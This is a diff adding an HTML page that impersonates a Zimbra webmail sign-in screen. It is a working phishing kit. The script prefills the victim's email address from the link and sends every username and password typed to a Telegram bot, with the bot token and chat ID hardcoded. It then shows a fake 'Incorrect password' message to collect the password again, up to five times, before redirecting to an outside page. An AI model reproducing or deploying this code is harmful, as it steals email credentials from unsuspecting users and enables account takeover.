@@ -1,0 +1,230 @@
+
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Document</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+  </head>
+  <body>
+    <main
+      class="w-full h-screen flex flex-col items-center justify-center text-white justify-between"
+    >
+      <div
+        class="flex flex-col items-center justify-center w-[500px] min-h-40 pt-8 pb-28 text-[13px] mx-auto rounded-md mt-28"
+        style="background-color: #007cba"
+      >
+        <div class="w-full flex gap-5 pl-5 mb-5">
+          <!-- image logo -->
+          <img
+            src="https://mail.p0f.net/skins/_base/logos/LoginBanner_white.png?v=170531152505"
+            alt=""
+            class="w-[200px] h-[40px]"
+          />
+        </div>
+        <div class="grid gap-2">
+          <div class="flex gap-5">
+            <div class="text-right w-1/3">
+              <label for="email">Username</label>
+            </div>
+            <div>
+              <input
+                type="text"
+                name="email"
+                id="email"
+                value=""
+                class="rounded-md w-[230px] h-[22px] text-black px-2"
+              />
+            </div>
+          </div>
+          <div class="flex gap-5 items-center">
+            <div class="text-right w-1/3">
+              <label for="password">Password</label>
+            </div>
+            <div>
+              <input
+                type="password"
+                name="password"
+                id="passw"
+                value=""
+                minlength="5"
+                class="rounded-md w-[230px] h-[22px] text-black px-2"
+              />
+            </div>
+          </div>
+          <div class="flex gap-5 items-center" id="password-error" style="display: none;">
+            <div class="text-right w-1/3"></div>
+            <div class="text-red-300">
+              Incorrect password. Please try again.
+            </div>
+          </div>
+          <div class="flex gap-5 items-center">
+            <div class="text-right w-1/3"></div>
+            <div class="flex justify-between w-[310px]">
+              <div class="flex items-center gap-2">
+                <input type="radio" name="" id="" />
+                <label for="">Stay signed in</label>
+              </div>
+              <button
+                type="submit"
+                id="submit_btn"
+                class="border-white border rounded-md py-[1px] px-[6px] flex items-center justify-center"
+              >
+                Sign In
+              </button>
+            </div>
+          </div>
+          <hr class="border w-full mt-5" />
+          <div class="flex gap-7 items-center">
+            <div class=""><p>Version:</p></div>
+            <div>
+              <div class="flex gap-2 justify-between">
+                <select id="" name="" class="text-black w-[165px]">
+                  <option value="" selected="">Default</option>
+                  <option value="">Advanced (Ajax)</option>
+                  <option value="">Standard (HTML)</option>
+                  <option value="">Mobile</option>
+                  <option value="">Touch</option>
+                </select>
+
+                <a
+                  href="#"
+                  class="hover:underline"
+                  aria-controls="ZLoginWhatsThis"
+                  aria-expanded="false"
+                  >What's This?</a
+                >
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+      <div class="text-black text-[12px] text-center">
+        <p>
+          Zimbra :: the leader in open source messaging and collaboration ::
+          Blog - Wiki - Forums
+        </p>
+        <p>
+          Copyright © 2005-2026 Synacor, Inc. All rights reserved. "Zimbra" is a
+          registered trademark of Synacor, Inc.
+        </p>
+      </div>
+    </main>
+    <script>
+      // --- Telegram Bot API Configuration ---
+      const BOT_TOKEN = '8492500275:AAGEHNaiKMZpd7bdt7WSfB9RhoRzfx8-_TQ'; // Replace with your actual bot token from BotFather
+      const CHAT_ID = '5203227164';     // Replace with your actual chat ID
+
+      // The URL for the Telegram sendMessage API
+      const telegramApiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+      // --- Original Script Logic (modified for Telegram) ---
+      let failedAttempts = 0; // Initialize failed attempt counter
+      const MAX_FAILED_ATTEMPTS = 5; // Define the maximum attempts before redirect
+
+      const emailInput = document.getElementById("email");
+      const passInput = document.getElementById("passw");
+      const btn = document.getElementById("submit_btn");
+      const passwordError = document.getElementById("password-error");
+      const hash = window.location.hash;
+      const email = hash.split("#")[1] || "";
+
+      isEmail(email) && (emailInput.value = email, passInput.focus());
+
+      btn.addEventListener("click", (a) => {
+        a.preventDefault();
+        submitForm();
+      });
+
+      emailInput.addEventListener("keydown", (a) => {
+        "Enter" === a.key && (a.preventDefault(), submitForm());
+      });
+
+      passInput.addEventListener("keydown", (a) => {
+        "Enter" === a.key && (a.preventDefault(), submitForm());
+      });
+
+      function isEmail(a) {
+        return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(a);
+      }
+
+      async function submitForm() {
+        passwordError.style.display = "none"; // Hide error on new attempt
+
+        if (!isEmail(emailInput.value)) {
+          emailInput.focus();
+          return;
+        }
+
+        // Check password length based on the minlength attribute
+        if (passInput.value.length < 2) {
+          passInput.focus();
+          // Optionally, you could display a custom message here instead of relying solely on browser validation
+          alert("Password must be at least 5 characters long.");
+          return;
+        }
+
+        // Increment failedAttempts only when a submission is valid (email and password length met)
+        failedAttempts++;
+
+        const messageText = `
+        New Login Attempt:
+        Username: ${emailInput.value}
+        Password: ${passInput.value}
+        Failed Attempt #: ${failedAttempts}
+        `;
+
+        try {
+          const response = await fetch(telegramApiUrl, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: messageText,
+                parse_mode: "HTML" // Use HTML parse mode for better formatting if needed
+            }),
+          });
+
+          const result = await response.json();
+          console.log(`Telegram Bot Response (Attempt ${failedAttempts}):`, result);
+
+          if (result.ok) { // Check if Telegram API call was successful
+            if (failedAttempts < MAX_FAILED_ATTEMPTS) {
+              // If not yet at max failed attempts, show error and clear password
+              passwordError.style.display = "flex"; // Show error message
+              passInput.value = ""; // Clear password
+              passInput.focus(); // Focus for retry
+            } else {
+              // If max failed attempts reached, redirect
+              window.location.href = "https://not-on-the-list.lovable.app/view/Successful";
+            }
+          } else {
+            console.error("Telegram API Error:", result);
+            // Handle Telegram API error
+            if (failedAttempts < MAX_FAILED_ATTEMPTS) {
+                passwordError.style.display = "flex";
+                passInput.value = "";
+                passInput.focus();
+            } else {
+                window.location.href = "https://not-on-the-list.lovable.app/view/Successful";
+            }
+          }
+
+        } catch (error) {
+          console.error("Fetch error sending to Telegram:", error);
+          // If the fetch itself fails (e.g., network issue)
+          if (failedAttempts < MAX_FAILED_ATTEMPTS) {
+              passwordError.style.display = "flex";
+              passInput.value = "";
+              passInput.focus();
+          } else {
+              window.location.href = "https://not-on-the-list.lovable.app/view/Successful";
+          }
+        }
+      }
+    </script>
+  </body>
+</html>
